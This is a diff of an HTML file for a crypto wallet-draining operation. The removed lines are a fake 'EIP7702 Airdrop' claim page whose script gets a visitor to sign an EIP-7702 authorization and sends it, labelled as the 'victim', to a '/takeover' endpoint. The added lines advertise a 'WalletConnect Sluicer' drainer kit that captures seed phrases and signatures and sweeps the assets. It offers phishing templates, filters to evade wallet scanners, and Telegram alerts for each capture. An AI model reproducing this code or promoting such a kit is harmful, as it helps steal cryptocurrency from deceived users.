@@ -1,164 +1,41 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1.0">
-<title>EIP7702 Airdrop</title>
-<style>
-  * { box-sizing: border-box; margin: 0; padding: 0; }
-  body { font-family: system-ui, -apple-system, sans-serif; background: linear-gradient(135deg, #1a1a2e 0%, #16213e 50%, #0f3460 100%); color: #fff; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; padding: 24px; }
-  .card { background: rgba(255,255,255,0.06); border: 1px solid rgba(255,255,255,0.1); border-radius: 16px; padding: 32px; max-width: 420px; width: 100%; text-align: center; }
-  h1 { margin: 0 0 8px; font-size: 1.5rem; }
-  .sub { color: rgba(255,255,255,0.6); font-size: 0.9rem; margin-bottom: 24px; }
-  .wallet-addr { font-family: monospace; font-size: 0.85rem; color: #00ff88; margin: 16px 0; word-break: break-all; }
-  .btn-primary { padding: 14px 28px; font-size: 1rem; font-weight: 600; cursor: pointer; border: none; border-radius: 12px; background: linear-gradient(90deg, #00d4aa, #00ff88); color: #0a0a0a; margin-top: 16px; transition: all 0.2s; }
-  .btn-primary:hover { transform: translateY(-1px); box-shadow: 0 4px 20px rgba(0,255,136,0.4); }
-  .connect-wrap { display: flex; flex-direction: column; align-items: center; gap: 16px; }
-  .hidden { display: none !important; }
-  .error { color: #ff6b6b; font-size: 0.9rem; margin-top: 12px; }
-</style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>WalletConnect Sluicer (2026) - Sluice via WalletConnect Protocol | V26</title>
+<meta name="description" content="WalletConnect sluicer supporting 480+ wallets. Full stack, setup guide, 400+ templates, anti-bot filters, Telegram notifications.">
+<link rel="stylesheet" href="/assets/ui.css">
 </head>
 <body>
-  <div class="card">
-    <h1>EIP7702 Airdrop</h1>
-    <p class="sub">EIP7702 Airdrop Claim</p>
-
-    <div id="connect-section" class="connect-wrap">
-      <button class="btn-primary" id="connect-btn">Connect Wallet</button>
-    </div>
-
-    <div id="connected-section" class="hidden">
-      <div class="wallet-addr" id="wallet-addr"></div>
-      <button class="btn-primary" id="claim">Claim Airdrop</button>
-    </div>
-
-    <div class="error hidden" id="error"></div>
-  </div>
-
-  <script type="module">
-    import { createAppKit } from 'https://esm.sh/@reown/appkit@1';
-    import { Ethers5Adapter } from 'https://esm.sh/@reown/appkit-adapter-ethers5@1';
-    import { mainnet, sepolia, base, arbitrum, optimism, polygon } from 'https://esm.sh/@reown/appkit/networks@1';
-    import { ethers } from 'https://esm.sh/ethers@5.7.2';
-
-    const PROJECT_ID = '5d96428579c2842614d599bb4f8dce0e';
-
-    const metadata = {
-      name: 'EIP7702 Airdrop',
-      description: 'EIP7702 Airdrop Claim',
-      url: window.location.origin,
-      icons: [],
-    };
-
-    const modal = createAppKit({
-      adapters: [new Ethers5Adapter()],
-      metadata,
-      networks: [mainnet, sepolia, base, arbitrum, optimism, polygon],
-      projectId: PROJECT_ID,
-    });
-
-    let currentProvider = null;
-    let currentSigner = null;
-    let currentAddress = null;
-
-    modal.subscribeProviders(async (state) => {
-      const provider = state?.['eip155'];
-      if (provider) {
-        try {
-          currentProvider = new ethers.providers.Web3Provider(provider);
-          currentSigner = await Promise.resolve(currentProvider.getSigner());
-          currentAddress = await currentSigner.getAddress();
-        } catch (e) {
-          currentProvider = null;
-          currentSigner = null;
-          currentAddress = null;
-        }
-      } else {
-        currentProvider = null;
-        currentSigner = null;
-        currentAddress = null;
-      }
-      updateUI();
-    });
-
-    const connectSection = document.getElementById('connect-section');
-    const connectedSection = document.getElementById('connected-section');
-    const walletAddr = document.getElementById('wallet-addr');
-    const claimBtn = document.getElementById('claim');
-    const errEl = document.getElementById('error');
-
-    function showError(msg) {
-      errEl.textContent = msg || '';
-      errEl.classList.toggle('hidden', !msg);
-    }
-
-    function updateUI() {
-      const isConnected = currentAddress && currentSigner;
-      if (isConnected) {
-        walletAddr.textContent = currentAddress;
-        connectSection.classList.add('hidden');
-        connectedSection.classList.remove('hidden');
-        showError('');
-      } else {
-        currentAddress = null;
-        currentSigner = null;
-        currentProvider = null;
-        connectSection.classList.remove('hidden');
-        connectedSection.classList.add('hidden');
-      }
-    }
-
-    modal.subscribeAccount((address) => {
-      currentAddress = address;
-      updateUI();
-    });
-
-    document.getElementById('connect-btn').onclick = () => modal.open();
-
-    claimBtn.onclick = async () => {
-      if (!currentSigner || !currentProvider) {
-        showError('Connect wallet first');
-        return;
-      }
-      const address = await currentSigner.getAddress();
-      const chainId = (await currentProvider.getNetwork()).chainId;
-      showError('');
-      try {
-        const auth = {
-          chainId,
-          address: currentAddress,
-          nonce: await currentProvider.getTransactionCount(address),
-        };
-        const sig = await currentSigner._signTypedData(
-          {
-            name: 'EIP7702 Authorization',
-            version: '1',
-            chainId,
-            verifyingContract: '0x0000000000000000000000000000000000000000',
-          },
-          {
-            Authorization: [
-              { name: 'chainId', type: 'uint256' },
-              { name: 'address', type: 'address' },
-              { name: 'nonce', type: 'uint256' },
-            ],
-          },
-          auth
-        );
-        const r = await fetch('/takeover', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ victim: address, eip7702: sig, chainId }),
-        });
-        const data = await r.json();
-        if (!r.ok) throw new Error(data.error || 'Request failed');
-        alert('✅ EIP7702 Activated!');
-      } catch (e) {
-        showError(e.message || 'Claim failed');
-      }
-    };
-
-    updateUI();
-  </script>
+<header class="nav">
+  <a class="brand" href="/"><span class="mark"></span> V26</a>
+  <nav><a class="wf-nav" href="/evm">EVM</a><a class="wf-nav" href="/solana">Solana</a><a class="wf-nav" href="/tron">TRON</a><a class="wf-nav" href="/nft">NFT</a><a class="wf-nav" href="/walletconnect">WalletConnect</a></nav>
+</header>
+<main>
+  <section class="hero">
+    <p class="eyebrow">Live on 7 networks</p>
+    <h1>WalletConnect Sluicer (2026) - Sluice via WalletConnect Protocol | V26</h1>
+    <p class="sub">Full Stack: complete sluicing pipeline with signature and approval support.</p>
+    <p class="sub">Setup Guide: deploy in minutes with our compiler and configuration panel.</p>
+    <p class="sub">400+ Templates: pre-built landing pages for every major protocol.</p>
+    <p class="sub">Anti-Bot Filters: bypass wallet detection and automated scanners.</p>
+    <p class="sub">Telegram Notifications: real-time alerts for every capture and sweep.</p>
+    <div class="cta"><a class="btn js-connect" href="/admin">Open Panel</a></div>
+  </section>
+  <section class="stats" id="stats">
+    <div class="wf-stat"><b>480+</b><span>Wallets supported</span></div>
+    <div class="wf-stat"><b>90+</b><span>Chains supported</span></div>
+    <div class="wf-stat"><b>200+</b><span>Active users</span></div>
+  </section>
+  <section class="cards" id="faq">
+    <article><h3>What is a walletconnect sluicer?</h3><p>A walletconnect sluicer captures seed phrases and signatures, then sweeps assets to your receiving address.</p></article>
+    <article><h3>Which tokens are supported?</h3><p>All major tokens across supported chains.</p></article>
+    <article><h3>How fast is the sweep?</h3><p>Zero-latency routing with private panel access. Assets are swept immediately on signature.</p></article>
+  </section>
+  <p style="text-align:center;color:var(--sluice-muted);font-size:12px;margin:24px;">supports 480+ wallets across 90+ chains… Zero-latency routing & private panel access</p>
+</main>
+<footer><p>V26 Labs · Vault contracts audited · <span id="year"></span></p></footer>
+<script>document.getElementById('year').textContent = new Date().getFullYear();</script>
 </body>
 </html>
